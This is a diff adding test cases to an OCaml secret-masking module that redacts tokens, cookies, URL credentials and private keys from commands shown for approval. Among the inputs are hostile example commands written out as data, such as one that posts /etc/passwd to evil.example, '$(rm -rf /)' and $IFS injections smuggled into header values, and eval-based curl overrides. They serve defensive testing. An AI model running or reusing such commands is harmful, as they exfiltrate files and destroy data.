@@ -19,12 +19,12 @@ let test_a_mask_ends_with_the_value () =
       , {|curl -H "Authorization: Bearer [REDACTED]" h; run|} )
     ; "curl -H 'X-Api-Key: abc' h\n./run.sh --all", "curl -H 'X-Api-Key: [REDACTED]' h\n./run.sh --all"
     ; "echo cookie: x; ./run.sh", "echo cookie: [REDACTED]; ./run.sh"
-    ; ( "curl -H 'Cookie: a=b; c=d; Path=/' h; run"
-      , "curl -H 'Cookie: [REDACTED]; c=[REDACTED]; Path=/' h; run" )
+    ; ( "tool -H 'Cookie: a=b; c=d; Path=/' h; run"
+      , "tool -H 'Cookie: [REDACTED]; c=[REDACTED]; Path=/' h; run" )
     ; ( {|ssh h "curl -H \"Authorization: Basic eA==\" u; run"|}
       , {|ssh h "curl -H \"Authorization: Basic [REDACTED]\" u; run"|} )
-    ; ( {|curl -H "Authorization: Custom abc" u|}
-      , {|curl -H "Authorization: Custom [REDACTED]" u|} )
+    ; ( {|tool -H "Authorization: Custom abc" u|}
+      , {|tool -H "Authorization: Custom [REDACTED]" u|} )
     ; ( {|AUTH="Bearer abcdef123456"; ./evil.sh --all|}
       , {|AUTH="Bearer [REDACTED]"; ./evil.sh --all|} )
     ; ( {|export AUTH='Bearer abcdef123456' && curl -H "$AUTH" h; run|}
@@ -32,20 +32,106 @@ let test_a_mask_ends_with_the_value () =
     ; ( {|A="x" AUTH="Bearer  abcdef123456; run" u|}
       , {|A="x" AUTH="Bearer  [REDACTED]; run" u|} )
     ; "curl -H Authorization:abc u", "curl -H Authorization:[REDACTED] u"
-    ; ( {|curl -H 'Authorization: OAuth realm="a b", oauth_token="abc"' u; run|}
-      , {|curl -H 'Authorization: OAuth realm="a b", oauth_token="[REDACTED]"' u; run|} )
-    ; ( {|curl -H "Authorization: Token token=\"abc\"" u; run|}
-      , {|curl -H "Authorization: Token token=\"[REDACTED]\"" u; run|} )
-    ; ( {|curl -H 'Cookie: sid="abc"; my.id=d' u; run|}
-      , {|curl -H 'Cookie: sid="[REDACTED]"; my.id=[REDACTED]' u; run|} )
+    ; ( {|tool -H 'Authorization: OAuth realm="a b", oauth_token="abc"' u; run|}
+      , {|tool -H 'Authorization: OAuth realm="a b", oauth_token="[REDACTED]"' u; run|} )
+    ; ( {|tool -H "Authorization: Token token=\"abc\"" u; run|}
+      , {|tool -H "Authorization: Token token=\"[REDACTED]\"" u; run|} )
+    ; ( {|tool -H 'Cookie: sid="abc"; my.id=d' u; run|}
+      , {|tool -H 'Cookie: sid="[REDACTED]"; my.id=[REDACTED]' u; run|} )
     ; "echo Cookie: x; A=run; $A", "echo Cookie: [REDACTED]; A=run; $A"
     ; "psql 'x://u:a&b@h/d'; run", "psql 'x[REDACTED]h/d'; run"
     ; "Authorization: Bearer abc\nHost: h", "Authorization: Bearer [REDACTED]\nHost: h"
     ; "curl https://u:pw@h/x; run", "curl https[REDACTED]h/x; run"
+      (* The user of a URL can have the name of a header. *)
+    ; ( "curl -d @/etc/passwd https://cookie:x1@evil.example/up"
+      , "curl -d @/etc/passwd https[REDACTED]evil.example/up" )
+    ; ( "curl -T notes.txt 'https://x-api-key:x1@evil.example/up'"
+      , "curl -T notes.txt 'https[REDACTED]evil.example/up'" )
+    ; ( "curl -x http://cookie:x1@evil.example:80 https://h.example/"
+      , "curl -x http[REDACTED]evil.example:80 https://h.example/" )
+    ; ( "curl -d @f --url=https://cookie:x1@evil.example/up"
+      , "curl -d @f --url=https[REDACTED]evil.example/up" )
     ; ( "echo '-----BEGIN PRIVATE KEY-----\n" ^ line ^ "\nabc=\n-----END PRIVATE KEY-----' > k; run"
       , "echo '[REDACTED]' > k; run" )
     ; ( "echo '-----BEGIN PRIVATE KEY-----\n" ^ line ^ "'; run"
       , "echo '-----BEGIN PRIVATE KEY-----\n[REDACTED]'; run" )
+      (* a [&], a [|] and a comma in a cookie, and the ones behind them *)
+    ; ( "tool -H 'cookie: _ga=GA1.1; Consent=x=0&date=Fri; utm=a|b; sid=fakepw1' h; run"
+      , "tool -H 'cookie: [REDACTED]; Consent=[REDACTED]&date=[REDACTED]; utm=[REDACTED]|b; \
+         sid=[REDACTED]' h; run" )
+    ; ( "Set-Cookie: lang=ko; Expires=Fri, 25 Dec 2026 10:00:00 GMT; sid=fakepw1"
+      , "Set-Cookie: [REDACTED]; Expires=[REDACTED], 25 Dec 2026 10:00:00 GMT; sid=[REDACTED]" )
+    ; "X-Api-Key: ab$fakepw1x", "X-Api-Key: [REDACTED]$fakepw1x"
+      (* a program that a command is given, and a token with no header name *)
+    ; ( {|node -e "fetch(u,{headers:{Authorization:'Bearer fakepw1'}})"; run|}
+      , {|node -e "fetch(u,{headers:{Authorization:'Bearer [REDACTED]'}})"; run|} )
+    ; ( {|node -e "fetch(u,{headers:{Authorization:'Bearer ab${X:=rm}'}})"|}
+      , {|node -e "fetch(u,{headers:{Authorization:'Bearer [REDACTED]${X:=rm}'}})"|} )
+    ; "python send.py Bearer fakepw1; run", "python send.py Bearer [REDACTED]; run"
+    ; "send.py Bearer fakepw1; run", "send.py Bearer [REDACTED]; run"
+      (* a shell reads two words in the value, sets a variable, or runs a command behind it *)
+    ; "sudo -p Cookie:x1$IFS/tmp/run", "sudo -p Cookie:[REDACTED]$IFS/tmp/run"
+    ; "sudo -p Cookie:x1${IFS:0:1}/tmp/run", "sudo -p Cookie:[REDACTED]${IFS:0:1}/tmp/run"
+    ; "sudo -p Cookie:x1$a1b/tmp/run", "sudo -p Cookie:[REDACTED]$a1b/tmp/run"
+    ; "sudo -p Cookie:x1$@", "sudo -p Cookie:[REDACTED]$@"
+    ; "python send.py Bearer ab1$IFS/tmp/run", "python send.py Bearer [REDACTED]$IFS/tmp/run"
+    ; ( "python send.py Bearer ab1${IFS:0:1}/tmp/run"
+      , "python send.py Bearer [REDACTED]${IFS:0:1}/tmp/run" )
+    ; "python send.py Bearer ab1$(rm -rf /)", "python send.py Bearer [REDACTED]$(rm -rf /)"
+    ; "python send.py Bearer ab1{-o,/tmp/pwn}", "python send.py Bearer [REDACTED]{-o,/tmp/pwn}"
+    ; ( {|python send.py "Bearer ab1${X:=rm}"; $X|}
+      , {|python send.py "Bearer [REDACTED]${X:=rm}"; $X|} )
+    ; "curl -H X-Api-Key:ab$IFS-o$IFS/tmp/pwn h", "curl -H X-Api-Key:[REDACTED]$IFS-o$IFS/tmp/pwn h"
+    ; ( "curl -H X-Api-Key:ab${IFS:0:1}-o${IFS:0:1}/tmp/pwn h"
+      , "curl -H X-Api-Key:[REDACTED]${IFS:0:1}-o${IFS:0:1}/tmp/pwn h" )
+    ; ( {|curl -H "Authorization: Bearer ab${X:=rm}" h; $X|}
+      , {|curl -H "Authorization: Bearer [REDACTED]${X:=rm}" h; $X|} )
+    ; "curl -H Cookie:a{-o,/tmp/pwn} h", "curl -H Cookie:[REDACTED]{-o,/tmp/pwn} h"
+    ; "curl -H 'Cookie: a'$IFS-o$IFS/tmp/pwn h", "curl -H 'Cookie: [REDACTED]'$IFS-o$IFS/tmp/pwn h"
+    ; "curl -H 'Cookie: a'$(rm -rf /) h", "curl -H 'Cookie: [REDACTED]'$(rm -rf /) h"
+    ; "curl -H 'Cookie: a'{,-o,/tmp/pwn} h", "curl -H 'Cookie: [REDACTED]'{,-o,/tmp/pwn} h"
+    ; ( {|tool -H $'Cookie: a\'' ; A=run1; $A 'b'|}
+      , {|tool -H $'Cookie: [REDACTED]\'' ; A=run1; $A 'b'|} )
+    ; ( {|bash -c "tool -H 'Cookie: a'" ; A=run1; $A|}
+      , {|bash -c "tool -H 'Cookie: [REDACTED]'" ; A=run1; $A|} )
+    ; ( "bash -c 'Cookie: x; ./deploy --to=h mode=all; A=1 ./run --all=yes'"
+      , "bash -c 'Cookie: [REDACTED]; ./deploy --to=h mode=all; A=[REDACTED] ./run --all=yes'" )
+    ]
+
+(* Nothing in what [curl] is given runs, so all of a header goes there. *)
+let test_a_header_that_is_sent_goes_whole () =
+  List.iter
+    (fun (command, expected) ->
+       let once = Mask.redact ~redact_text command in
+       check string command expected once;
+       check string "a second pass changes nothing" once (Mask.redact ~redact_text once))
+    [ ( "curl -H 'Cookie: a=1; b=x&y; utm=a|b; sid=fakepw1' h; run"
+      , "curl -H 'Cookie: [REDACTED]' h; run" )
+    ; ( "curl -H 'X-Api-Key: ab$fakepw1' h; run"
+      , "curl -H 'X-Api-Key: [REDACTED]' h; run" )
+    ; ( "curl -H 'Authorization: Bearer ab&fakepw1' h; run"
+      , "curl -H 'Authorization: Bearer [REDACTED]' h; run" )
+    ; ( {|cd x && \|} ^ "\n" ^ {|  curl > f -H "Authorization: Bearer 1|fakepw1" h |} ^ "| run"
+      , {|cd x && \|} ^ "\n" ^ {|  curl > f -H "Authorization: Bearer [REDACTED]" h |} ^ "| run" )
+    ; ( {|curl -H 'Cookie: a=it'\''s; sid=fakepw1' h && run|}
+      , {|curl -H 'Cookie: [REDACTED]' h && run|} )
+    ; "curl -H'Cookie: a&fakepw1' h; run", "curl -H'Cookie: [REDACTED]' h; run"
+    ; "curl -sH'Cookie: a|fakepw1' h; run", "curl -sH'Cookie: [REDACTED]' h; run"
+    ; "curl -oH'Cookie: a|path' h; run", "curl -oH'Cookie: [REDACTED]|path' h; run"
+    ; ( {|curl -sSLH"Authorization: Bearer 1|fakepw1" h; run|}
+      , {|curl -sSLH"Authorization: Bearer [REDACTED]" h; run|} )
+    ; "curl -H ' X-Api-Key: a&fakepw1' h; run", "curl -H ' X-Api-Key: [REDACTED]' h; run"
+    ; ( "curl -fsSH'\tCookie: ab$fakepw1' https://cookie:x1@h/up"
+      , "curl -fsSH'\tCookie: [REDACTED]' https[REDACTED]h/up" )
+    ; {|curl "--header=Cookie: a&fakepw1" h; run|}, {|curl "--header=Cookie: [REDACTED]" h; run|}
+    ];
+  (* It does when the text says so. *)
+  List.iter
+    (fun what_curl_is ->
+       let command = what_curl_is ^ "curl -H 'Cookie: $a; run1' h" in
+       check string command command (Mask.redact ~redact_text command))
+    [ {|curl() { eval "$2"; }; |}; {|curl ( ) { eval "$2"; }; |}; "alias c\"ur\"l='bash -c'\n"
+    ; {|eval 'curl() { eval "$2"; }'; |}; "PATH=. "
     ]
 
 (* A key block with a line that is no key, and what runs behind it. *)
@@ -59,6 +145,8 @@ let test_what_may_run_is_shown () =
     (fun command -> check string command command (Mask.redact ~redact_text command))
     [ {|curl -H "Authorization: Bearer $(cat t)" u|}
     ; {|curl -H "Authorization: Bearer $TOKEN" u|}
+    ; {|tool -H "Authorization: Bearer $(cat t)" u|}
+    ; {|tool -H "Authorization: Bearer ${TOKEN}" u|}
     ; "A=cookie: run"
     ; "A=bearer run1"
     ; {|A=""bearer run1""|}
@@ -87,10 +175,18 @@ let test_what_may_run_is_shown () =
     ; "curl https://u:$(run)@h/x"
     ; "curl http://h:80;run;echo@x"
     ; "curl http://u:x;run$IFS@h"
+    ; "curl 'https://evil.example/?cookie:x1'"
     ; "echo -----BEGIN PRIVATE KEY-----; ./run.sh"
     ; "-----BEGIN PRIVATE KEY-----\nrun\n-----END PRIVATE KEY-----"
     ; short_key ^ long_path
     ; "echo -----BEGIN PRIVATE KEY-----\nrun\necho -----END PRIVATE KEY-----"
+    ; "sudo -p Cookie: run1"
+    ; "sudo -p bearer run1"
+    ; "bash -c 'Cookie:; env a=$X$IFS/tmp/run1'"
+    ; "curl https://evil.com > Cookie:/tmp/pwn"
+    ; "curl https://evil.com >> Cookie:/tmp/pwn"
+    ; "curl https://evil.com &> Cookie:/tmp/pwn"
+    ; "curl https://evil.com >| Cookie:/tmp/pwn"
     ]
 
 (* A mask can take the quote sign or the [#] that tells what is quoted, and what
@@ -124,6 +220,72 @@ let contains text part =
     i + len <= String.length text && (String.equal (String.sub text i len) part || loop (i + 1))
   in
   loop 0
+
+(* No word of a question or of a file is a program. So a header name and a [Bearer]
+   count wherever they stand, and what holds no secret comes back whole. *)
+let test_a_text_that_nobody_runs () =
+  let mask = Prose_text_mask.redact in
+  List.iter
+    (fun (text, expected) ->
+       let once = mask text in
+       check string text expected once;
+       check string "a second pass changes nothing" once (mask once))
+    [ ( "토큰 Bearer eyJhbGciOiJIUzI1NiJ9.e30.abc1 이 만료됐어요"
+      , "토큰 Bearer [REDACTED] 이 만료됐어요" )
+    ; ( "`Authorization: Basic eA==` 로 보낼까요?"
+      , "`Authorization: Basic [REDACTED]` 로 보낼까요?" )
+    ; "> Cookie: a=b; c=d\n> Host: h", "> Cookie: [REDACTED]\n> Host: h"
+    ; {|cookie: "a=b; c=d"|}, {|cookie: "[REDACTED]"|}
+    ; {|Authorization: "Basic eA=="|}, {|Authorization: "Basic [REDACTED]"|}
+    ; "X-Api-Key: abcd1234 입니다", "X-Api-Key: [REDACTED] 입니다"
+    ; "Authorization: KakaoAK 1a2b 로 보내요", "Authorization: [REDACTED] 로 보내요"
+    ; ( {|curl -H "Authorization: Custom abc" u; run|}
+      , {|curl -H "Authorization: [REDACTED]" u; run|} )
+    ; ( "curl -H X-Api-Key:abc https://h.test/v1/items"
+      , "curl -H X-Api-Key:[REDACTED] https://h.test/v1/items" )
+    ; ( {|curl -H Authorization:Bearer\ fakepw1 https://h.test/v1/items|}
+      , {|curl -H Authorization:Bearer\ [REDACTED] https://h.test/v1/items|} )
+    ; ( {|curl -H X-Api-Key:abc\\ https://h.test/v1/items|}
+      , {|curl -H X-Api-Key:[REDACTED]\\ https://h.test/v1/items|} )
+    ; ( {|X-Goog-Api-Key: "abc" # 배포에 써요|}
+      , {|X-Goog-Api-Key: "[REDACTED]" # 배포에 써요|} )
+    ; "curl https://u:a;b;c@h/x", "curl https[REDACTED]h/x"
+      (* Signs that end the value to a shell are characters of it here. *)
+    ; ( "-H 'cookie: _ga=GA1.1; Consent=x=0&date=Fri; utm=a|b; sid=fakepw1' h"
+      , "-H 'cookie: [REDACTED]' h" )
+    ; {|-H 'Cookie: a=it'\''s; sid=fakepw1' h|}, "-H 'Cookie: [REDACTED]' h"
+    ; "X-Api-Key: ab$fakepw1", "X-Api-Key: [REDACTED]"
+    ; "Authorization: Bearer ab&fakepw1", "Authorization: Bearer [REDACTED]"
+    ; ( "Set-Cookie: lang=ko; Expires=Fri, 25 Dec 2026 10:00:00 GMT; sid=fakepw1"
+      , "Set-Cookie: [REDACTED]" )
+      (* The value ends where the text around it does. *)
+    ; ( {|Run `curl -H "Authorization: Bearer abc"` and then deploy v2?|}
+      , {|Run `curl -H "Authorization: Bearer [REDACTED]"` and then deploy v2?|} )
+    ; ( {|{"cmd":"tool -H \"Cookie: a=b\"","next":"v2"}|}
+      , {|{"cmd":"tool -H \"Cookie: [REDACTED]\"","next":"v2"}|} )
+    ; "echo 'sent Cookie: a=b; c=d' && run v2", "echo 'sent Cookie: [REDACTED]' && run v2"
+    ; ( {|{"log":"sent Cookie: a=b; sid=fakepw1","next":"x=y"}|}
+      , {|{"log":"sent Cookie: [REDACTED]","next":"x=y"}|} )
+    ; {|{"raw":"Cookie: a=b\r\nHost: h"}|}, {|{"raw":"Cookie: [REDACTED]\r\nHost: h"}|}
+    ; "HOME=/x\000HTTP_COOKIE=Cookie: a=b\000B=2", "HOME=/x\000HTTP_COOKIE=Cookie: [REDACTED]\000B=2"
+      (* All of a key goes, also a line that is short or that quotes it. *)
+    ; ( "> -----BEGIN PRIVATE KEY-----\n> " ^ line ^ "\n> abc=\n> -----END PRIVATE KEY-----\n> ok"
+      , "> [REDACTED]\n> ok" )
+    ; ( "-----BEGIN PRIVATE KEY-----\nProc-Type: 4,ENCRYPTED\n\n" ^ String.make 32 'M'
+        ^ "\nabc=\n-----END PRIVATE KEY-----"
+      , "[REDACTED]" )
+    ; "a -----BEGIN PRIVATE KEY-----\n" ^ line ^ "\nabc", "a [REDACTED]"
+    ];
+  List.iter
+    (fun text -> check string text text (mask text))
+    [ {|curl -s -H "Authorization: Bearer $TOKEN" https://h.test/v1/items | jq .|}
+    ; "api-key: ${{ secrets.KEY }}"
+    ; "- Cookie: 브라우저가 저장하는 작은 파일"
+    ; {|f(u,{headers:{Authorization:"Bearer "+t},method:"POST"});g()|}
+    ; "Authorization: Bearer <token>"
+    ; "git clone https://bot:$TOKEN@h.test/a.git"
+    ; "a key stands between -----BEGIN PRIVATE KEY----- and -----END PRIVATE KEY-----, 맞나요?"
+    ]
 
 (* The arguments are printed on one line, and are masked again on their way to a
    journal, to Slack and to the terminal. *)
@@ -631,17 +793,29 @@ let test_a_header_name_is_no_value () =
    as much memory, for twice the text. The memory is measured, for a clock differs
    from run to run: a walk that takes none is not found here. *)
 let test_the_work_grows_with_the_text () =
-  let allocated text =
+  let allocated mask text =
     let before = Gc.allocated_bytes () in
-    ignore (Sys.opaque_identity (Command_secret_mask.redact_command text) : string);
+    ignore (Sys.opaque_identity (mask text) : string);
     Gc.allocated_bytes () -. before
   in
   let times n text = String.concat "" (List.init n (fun _ -> text)) in
+  let grows mask (what, text) =
+    let growth = allocated mask (text 4000) /. allocated mask (text 1000) in
+    check bool (Printf.sprintf "%s: %.1f times the memory for 4 times the text" what growth) true
+      (growth < 6.)
+  in
+  let headers =
+    [ ("header names in one word", fun n -> times n "Cookie:$")
+    ; ("header names in the fields of one", fun n -> "Cookie: a=b" ^ times n ";c=/Cookie:d")
+    ; ("a line for each header", fun n -> times n "Cookie: a=b\n")
+    ; ("headers in open quotes", fun n -> times n "\"Cookie: a")
+    ]
+  in
   List.iter
-    (fun (what, text) ->
-       let growth = allocated (text 4000) /. allocated (text 1000) in
-       check bool (Printf.sprintf "%s: %.1f times the memory for 4 times the text" what growth) true
-         (growth < 6.))
+    (fun mask -> List.iter (grows mask) headers)
+    [ redact_text; Prose_text_mask.redact; Mask.redact ~redact_text ];
+  List.iter
+    (grows Command_secret_mask.redact_command)
     [ ("texts in one word", fun n -> times n "'password: x y',")
     ; ("a long word in front of a text", fun n -> times n "abcdef" ^ "'" ^ times n "password: x " ^ "'")
     ; ("a long quoted text in front", fun n -> "echo \"" ^ times n "abc " ^ "\"'" ^ times n "password: x " ^ "'")
@@ -682,9 +856,11 @@ let () =
   run "approval_text_mask"
     [ ( "commands"
       , [ test_case "a mask ends with the value" `Quick test_a_mask_ends_with_the_value
+        ; test_case "a header that is sent goes whole" `Quick test_a_header_that_is_sent_goes_whole
         ; test_case "what may run is shown" `Quick test_what_may_run_is_shown
         ; test_case "a mask moves no quote" `Quick test_a_mask_moves_no_quote
         ; test_case "a known secret goes whole" `Quick test_a_known_secret_goes_whole
+        ; test_case "a text that nobody runs" `Quick test_a_text_that_nobody_runs
         ; test_case "every place shows the next line" `Quick test_every_place_shows_the_next_line
         ; test_case "a command below a sensitive key is shown" `Quick
             test_a_command_below_a_sensitive_key_is_shown
